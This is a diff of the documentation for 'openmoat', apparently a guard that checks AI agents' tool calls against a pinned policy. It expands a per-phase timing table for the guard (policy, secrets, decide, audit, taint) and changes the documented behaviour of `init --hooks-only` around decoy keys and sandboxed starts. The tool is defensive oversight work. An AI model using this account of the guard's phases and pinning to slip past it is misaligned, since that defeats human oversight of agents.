+(reading and parsing the call, checking the policy lock, placing the call, loading its
+context, the policy, the secrets and the search path snapshot, compiling the policy,
+deciding, opening the audit log, reading the session's earlier calls, writing the
+session cache and the audit log). `openmoat audit stats` prints a table of them after
+the per-agent table:
 
 ```text
 time per guard phase, all calls in the table (`record` counts up to the row's write):
-  phase     calls  p50 ms  p95 ms  p99 ms
-  stdin         4     0.1     0.1     0.1
-  lock          4     4.0     8.0     8.0
-  compile       4     9.0     9.0     9.0
-  record        4     1.5     1.5     1.5
+  phase      calls  p50 ms  p95 ms  p99 ms
+  stdin          4     0.1     0.1     0.1
+  parse          4     0.4     0.5     0.5
+  lock           4     4.0     8.0     8.0
+  placed         4     0.6     0.7     0.7
+  context        4     3.0     3.4     3.4
+  policy         4     5.0     5.6     5.6
+  secrets        4     0.1     0.1     0.1
+  snapshot       4     0.3     0.3     0.3
+  compile        4     9.0     9.0     9.0
+  decide         4     2.0     2.4     2.4
+  audit          4     1.0     1.2     1.2
+  taint          4     2.5     3.1     3.1
+  record         4     1.5     1.5     1.5
 ```
 
-`calls` is how many calls went through the phase. `--format json` gives the same as
+`calls` is how many calls went through the phase. [DISTURBANCE.md](DISTURBANCE.md#what-each-number-means)
+says what each phase covers; rows from builds with the coarser split keep their names. `--format json` gives the same as
 `phases` in `overall` and in each agent, in microseconds (`p50_us`, `p95_us`, `p99_us`,
 `max_us`). Rows an older build wrote have no phase times, so the table is missing until
 new calls are recorded. Only durations and the phase names are stored
@@ -1785,7 +2114,8 @@ new calls are recorded. Only durations and the phase names are stored
 
 `openmoat init --hooks-only` writes and pins the agents' hooks and nothing else: no
 agent sandbox, no MCP step (the server definitions are neither pinned nor wrapped)
-and no opt-in question. Over a readable lock the other agents' pins, the MCP pins
+and no decoy keys or sandboxed start (`--decoys` and `--sandboxed-start` are refused with
+it). Over a readable lock the other agents' pins, the MCP pins
 and the sandbox pins stay as they are, and the chosen agents' hook files are added;
 without a lock, or with one that cannot be read, every installed hook is pinned, as
 a plain `init` does. A server the lock does not pin yet waits for `openmoat mcp
@@ -1802,7 +2132,7 @@ openmoat init --hooks-only --hosts codex --format json
 
 ```json
 {
-  "version": "0.28.0", "dry_run": false, "hooks_only": true,
+  "version": "0.32.0", "dry_run": false, "hooks_only": true,
   "home": "/Users/you/.moat", "binary": "/usr/local/bin/openmoat",
   "binary_sha256": "<the hash the lock records>",
   "lock_path": "/Users/you/.moat/policy.lock", "policy_path": "/Users/you/.moat/policy.yaml",
